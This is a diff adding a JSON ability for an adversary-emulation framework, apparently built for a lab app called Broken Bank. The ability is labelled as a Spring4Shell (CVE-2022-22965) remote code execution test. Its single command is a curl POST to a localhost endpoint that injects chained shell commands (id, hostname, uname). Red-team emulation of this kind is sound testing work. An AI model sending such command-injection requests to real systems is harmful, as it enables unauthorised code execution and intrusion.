@@ -1,0 +1,54 @@
+﻿{
+    "ability_id":  "b79e89b5-686e-4926-b46e-c87b44ba98ef",
+    "tactic":  "execution",
+    "technique_name":  "Exploit Public-Facing Application",
+    "technique_id":  "T1190",
+    "name":  "BB-Spring4Shell",
+    "description":  "CVE-2022-22965 Spring4Shell via Tomcat data binding to achieve RCE on Java backend [Ability created for Broken Bank]",
+    "executors":  [
+                      {
+                          "name":  "sh",
+                          "platform":  "linux",
+                          "command":  "curl -s -X POST http://localhost:9999/exploit-app/execute -d \u0027cmd=id\u0026\u0026hostname\u0026\u0026uname+-a\u0027",
+                          "code":  null,
+                          "language":  null,
+                          "build_target":  null,
+                          "payloads":  [
+
+                                       ],
+                          "uploads":  [
+
+                                      ],
+                          "timeout":  60,
+                          "parsers":  [
+
+                                      ],
+                          "cleanup":  [
+
+                                      ],
+                          "variations":  [
+
+                                         ],
+                          "additional_info":  {
+
+                                              }
+                      }
+                  ],
+    "requirements":  [
+
+                     ],
+    "privilege":  "",
+    "repeatable":  false,
+    "buckets":  [
+                    "execution"
+                ],
+    "additional_info":  {
+
+                        },
+    "access":  {
+
+               },
+    "singleton":  false,
+    "plugin":  "",
+    "delete_payload":  true
+}
